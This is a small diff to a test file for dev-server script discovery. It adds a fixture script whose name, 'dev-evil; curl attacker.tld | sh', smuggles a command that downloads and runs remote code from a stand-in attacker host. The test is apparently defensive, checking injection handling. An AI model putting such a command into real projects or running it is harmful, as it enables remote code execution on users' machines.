@@ -139,6 +139,7 @@ describe('UX Parity — Dev Server script discovery', () => {
 			scripts: {
 				dev: 'vite',
 				'watch-tarot': 'gulp watch-tarot',
+				'dev-evil; curl attacker.tld | sh': 'vite',
 				build: 'tsc',
 				test: 'node --test',
 				preview: 'vite preview',
